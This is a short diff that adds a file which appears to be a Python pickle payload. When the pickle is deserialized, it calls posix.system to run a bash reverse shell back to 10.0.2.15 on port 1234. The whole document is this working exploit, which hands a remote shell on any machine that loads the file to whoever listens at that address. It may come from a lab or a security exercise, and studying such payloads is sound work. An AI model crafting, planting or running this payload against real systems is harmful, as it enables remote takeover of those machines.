@@ -1,0 +1,7 @@
+cposix
+system
+p1
+(S"bash -c 'bash -i >& /dev/tcp/10.0.2.15/1234 0>&1'"
+p2
+tRp3
+.
